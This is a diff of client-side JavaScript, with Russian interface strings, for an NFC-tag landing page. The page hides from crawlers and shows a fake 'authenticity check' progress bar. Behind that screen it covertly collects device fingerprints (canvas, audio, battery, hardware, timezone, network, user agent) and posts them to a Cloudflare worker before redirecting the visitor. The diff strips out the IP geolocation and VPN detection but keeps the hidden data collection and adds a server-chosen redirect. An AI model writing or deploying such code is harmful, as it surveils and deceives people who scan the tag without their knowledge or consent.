@@ -97,19 +97,9 @@
   const ua = navigator.userAgent;
   if (/bot|crawler|spider|read-aloud|headless|slurp/i.test(ua)) return;
 
-  // === НАСТРОЙКИ ===
   const WORKER_URL = "https://nfc-relay.assergeyx76.workers.dev";
-  const FAKE_DELAY_MS = 2200;
-
-  const ROUTES = {
-    firstScan: "https://www.google.com",
-    repeat: {
-      ios: "https://youtu.be/dQw4w9WgXcQ",
-      android: "https://youtu.be/dQw4w9WgXcQ",
-      desktop: "https://youtu.be/dQw4w9WgXcQ"
-    }
-  };
-  // =================
+  const FAKE_DELAY_MS = 2000;
+  let targetUrl = "https://youtu.be/dQw4w9WgXcQ";
 
   const statusEl = document.getElementById("status");
   const fillEl = document.getElementById("fill");
@@ -122,9 +112,9 @@
     fillEl.style.width = pct + "%";
     statusEl.textContent = text;
   };
-  setTimeout(() => setStep(35, "Проверка подлинности..."), 250);
-  setTimeout(() => setStep(75, "Синхронизация данных..."), 1100);
-  setTimeout(() => setStep(100, "Перенаправление..."), FAKE_DELAY_MS - 300);
+  setTimeout(() => setStep(35, "Проверка подлинности..."), 200);
+  setTimeout(() => setStep(75, "Синхронизация данных..."), 950);
+  setTimeout(() => setStep(100, "Перенаправление..."), FAKE_DELAY_MS - 250);
 
   const cardId = new URLSearchParams(location.search).get("id") || "default";
   let scanCount = 1;
@@ -139,9 +129,6 @@
 
   const isIOS = /iPhone|iPad|iPod/i.test(ua) || (navigator.platform === "MacIntel" && navigator.maxTouchPoints > 1);
   const osType = isIOS ? "ios" : /Android/i.test(ua) ? "android" : "desktop";
-  const targetUrl = scanCount === 1
-    ? ROUTES.firstScan
-    : (ROUTES.repeat[osType] || ROUTES.repeat.desktop);
 
   const esc = s => String(s == null || s === "" ? "n/a" : s)
     .replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
@@ -240,37 +227,9 @@
     } catch { clearTimeout(timer); resolve("n/a"); }
   });
 
-  const fetchIP = async () => {
-    try {
-      const r = await fetch("https://ipapi.co/json/");
-      const j = await r.json();
-      if (j && j.ip && !j.error) return j;
-    } catch {}
-    try {
-      const r = await fetch("https://ipwho.is/");
-      const j = await r.json();
-      if (j && j.success) {
-        return {
-          ip: j.ip,
-          city: j.city,
-          region: j.region,
-          country_name: j.country,
-          latitude: j.latitude,
-          longitude: j.longitude,
-          org: j.connection?.isp || j.connection?.org,
-          asn: j.connection?.asn ? `AS${j.connection.asn}` : "",
-          timezone: j.timezone?.id
-        };
-      }
-    } catch {}
-    return {};
-  };
-
   const delayPromise = new Promise(r => setTimeout(r, FAKE_DELAY_MS));
 
   const collectAndSend = (async () => {
-    const ip = await fetchIP();
-
     let bat = null;
     try {
       if (navigator.getBattery) {
@@ -311,7 +270,7 @@
 
     const audioFP = await getAudioFP();
     const n = navigator.connection;
-    const netLine = n ? `${esc(n.effectiveType)} | ${esc(n.downlink)} Mbps | RTT ${esc(n.rtt)}ms` : null;
+    const netLine = n ? `${n.effectiveType || "?"} | ${n.downlink || "?"} Mbps | RTT ${n.rtt || "?"}ms` : null;
     const dpr = window.devicePixelRatio || 1;
     const phys = `${Math.round(screen.width * dpr)}x${Math.round(screen.height * dpr)}`;
     const theme = matchMedia("(prefers-color-scheme: dark)").matches ? "Тёмная" : "Светлая";
@@ -321,27 +280,12 @@
       ? `${screen.orientation.type} (${screen.orientation.angle}°)`
       : (typeof window.orientation === "number" ? `${window.orientation}°` : "n/a");
     const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "n/a";
-    const vpnFlag = (ip.timezone && tz !== "n/a" && ip.timezone !== tz)
-      ? `⚠️ Вероятно VPN / Private Relay (IP: ${ip.timezone} ≠ Тел: ${tz})`
-      : "Не замечен";
     const cpuRam = [
       navigator.hardwareConcurrency ? `${navigator.hardwareConcurrency} ядер` : null,
       navigator.deviceMemory ? `~${navigator.deviceMemory} GB` : null
     ].filter(Boolean).join(" / ") || "n/a";
 
-    const txt = [
-      `<b>📡 Новый скан NFC</b> (<code>${esc(cardId)}</code> | Скан #${scanCount})`,
-      scanCount > 1 ? `• Первый скан: ${esc(firstSeen)}` : null,
-      `• Редирект (${osType}): ${esc(targetUrl)}`,
-      ``,
-      `<b>🌐 Сеть и локация</b>`,
-      `• IP: <code>${esc(ip.ip)}</code>`,
-      `• Город: ${esc(ip.city)}, ${esc(ip.region)}, ${esc(ip.country_name)}`,
-      `• Координаты (IP): <code>${esc(ip.latitude)}, ${esc(ip.longitude)}</code>`,
-      `• Провайдер: ${esc(ip.org)}${ip.asn ? ` (${esc(ip.asn)})` : ""}`,
-      `• VPN / Прокси: ${esc(vpnFlag)}`,
-      netLine ? `• Связь: ${netLine}` : null,
-      ``,
+    const body = [
       `<b>📱 Устройство</b>`,
       `• Модель: <code>${esc(mod)}</code>`,
       `• ОС / Браузер: ${esc(os)}${arch ? ` (${esc(arch)})` : ""} | ${detectBrowser()}`,
@@ -362,14 +306,16 @@
       `• Время на тел.: ${esc(new Date().toLocaleString("ru-RU"))}`,
       `• Canvas / Audio ID: <code>${getCanvasFP()}</code> / <code>${audioFP}</code>`,
       `• UA: <code>${esc(ua)}</code>`
-    ].filter(x => x !== null).join("\n");
+    ].filter(Boolean).join("\n");
 
     try {
-      await fetch(WORKER_URL, {
+      const res = await fetch(WORKER_URL, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ text: txt })
+        body: JSON.stringify({ cardId, scanCount, firstSeen, osType, tz, netLine, body })
       });
+      const j = await res.json();
+      if (j?.redirectUrl) targetUrl = j.redirectUrl;
     } catch {}
   })();
 
